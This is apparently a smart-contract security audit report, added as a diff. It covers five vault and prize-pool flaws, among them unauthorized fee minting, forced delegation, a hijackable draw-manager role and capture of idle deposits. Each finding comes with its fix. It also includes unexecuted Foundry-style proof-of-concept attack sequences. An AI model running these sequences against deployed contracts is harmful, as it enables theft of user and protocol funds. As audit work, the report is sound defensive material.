@@ -1,0 +1,143 @@
+## Findings
+
+Locations below use embedded file markers and exact source-line anchors. PoCs are Foundry-style test sequences derived from the code; they were not executed.
+
+### 1. `Vault.mintYieldFee` — Unauthorized withdrawal of accrued fees
+
+**Location:** `// src/Vault.sol`
+```solidity
+function mintYieldFee(uint256 _shares, address _recipient) external {
+```
+Vulnerable operation:
+```solidity
+_mint(_recipient, _shares);
+```
+
+**Reason:** Any caller can consume `_yieldFeeTotalSupply` and mint the corresponding shares to an arbitrary recipient. Neither the caller nor recipient is checked against `_yieldFeeRecipient`. Collateralization and amount checks do not establish authorization.
+
+**PoC:** Given a collateralized vault with accrued fees:
+```solidity
+uint256 fees = vault.yieldFeeTotalSupply();
+assertGt(fees, 0);
+
+vm.startPrank(attacker);
+vault.mintYieldFee(fees, attacker);
+vault.redeem(fees, attacker, attacker);
+vm.stopPrank();
+
+assertEq(vault.yieldFeeTotalSupply(), 0);
+```
+The attacker receives assets backing fees owed to the configured recipient.
+
+**Fix:** Require the caller to be `_yieldFeeRecipient`, or make minting permissionless but always mint to that configured address.
+
+### 2. `Vault.sponsor` / `sponsorWithPermit` — Unauthorized delegation of another user’s balance
+
+**Location:** `// src/Vault.sol`
+```solidity
+function sponsor(uint256 _assets, address _receiver) external returns (uint256) {
+```
+Both entry points reach this line in `_sponsor`:
+```solidity
+_twabController.sponsor(_receiver);
+```
+
+**Reason:** The caller controls `_receiver`, but sponsorship changes the delegation of that receiver’s **entire existing balance**, not merely the new deposit. No receiver authorization is required. The permit variant authenticates the depositor’s asset approval, not the receiver’s consent.
+
+**PoC:** Given a victim with existing shares, and an attacker funded with one asset unit:
+```solidity
+vm.startPrank(attacker);
+asset.approve(address(vault), 1);
+vault.sponsor(1, victim);
+vm.stopPrank();
+
+assertEq(
+    twab.delegateOf(address(vault), victim),
+    twab.SPONSORSHIP_ADDRESS()
+);
+```
+The victim loses future prize eligibility while this delegation remains active. A zero-asset call also works if the underlying yield vault accepts zero deposits.
+
+**Fix:** Require `_receiver == msg.sender` or explicit authorization from the receiver before changing delegation.
+
+### 3. `PrizePool.setDrawManager` — Unprotected initialization of a privileged role
+
+**Location:** `// lib/pt-v5-prize-pool/src/PrizePool.sol`
+```solidity
+function setDrawManager(address _drawManager) external {
+```
+Vulnerable assignment:
+```solidity
+drawManager = _drawManager;
+```
+
+**Reason:** When deployed with `drawManager == address(0)`, anyone can permanently appoint themselves. The attacker subsequently passes `onlyDrawManager`, allowing reserve withdrawals and selection of winning randomness. The source explicitly acknowledges this front-running risk.
+
+**PoC:** For a pool whose manager has not yet been initialized:
+```solidity
+vm.startPrank(attacker);
+pool.setDrawManager(attacker);
+pool.withdrawReserve(attacker, uint104(pool.reserve()));
+vm.stopPrank();
+
+assertEq(pool.drawManager(), attacker);
+```
+Withdrawal requires an available reserve; takeover itself does not.
+
+**Fix:** Initialize the manager in the constructor or restrict initialization to an authorized deployer/factory. Atomic deployment and initialization avoids the exposed initialization window.
+
+### 4. `Ownable.renounceOwnership` / `claimOwnership` — Pending owner can restore ownership after renunciation
+
+**Location:** `// lib/owner-manager-contracts/contracts/Ownable.sol`
+```solidity
+function renounceOwnership() external virtual onlyOwner {
+    _setOwner(address(0));
+}
+```
+
+**Reason:** Renunciation does not clear `_pendingOwner`. Consequently, the pending address remains authorized to call `claimOwnership()` and restore all owner privileges, contrary to the documented permanent removal of owner-only functionality.
+
+**PoC:**
+```solidity
+vm.startPrank(currentOwner);
+vault.transferOwnership(pending);
+vault.renounceOwnership();
+vm.stopPrank();
+
+assertEq(vault.owner(), address(0));
+
+vm.prank(pending);
+vault.claimOwnership();
+
+assertEq(vault.owner(), pending);
+```
+
+**Fix:** Clear `_pendingOwner` when renouncing ownership.
+
+### 5. `Vault.deposit` / `mint` through `_deposit` — Unauthenticated capture of idle assets
+
+**Location:** `// src/Vault.sol`, `_deposit`:
+```solidity
+uint256 _vaultAssets = _asset.balanceOf(address(this));
+...
+if (_assets > _vaultAssets) {
+```
+
+**Reason:** Existing vault assets are treated as payment for any caller’s deposit without recording who supplied them. If sufficient idle assets exist, the caller transfers nothing but receives redeemable shares. This affects all deposit wrappers using `_deposit`.
+
+**PoC:** Given a collateralized vault containing `idle > 0` directly held assets:
+```solidity
+uint256 idle = asset.balanceOf(address(vault));
+uint256 beforeBalance = asset.balanceOf(attacker);
+
+vm.startPrank(attacker);
+uint256 shares = vault.deposit(idle, attacker);
+vault.redeem(shares, attacker, attacker);
+vm.stopPrank();
+
+assertGt(asset.balanceOf(attacker), beforeBalance);
+```
+
+**Qualification:** This is conditional on exposed idle funds. An intentional pre-transfer workflow must transfer and deposit atomically; separate transactions permit theft. It does not directly enable withdrawal of other users’ shares.
+
+**Fix:** Pull the full deposit from the caller, or authenticate and account for caller-specific prepaid assets.
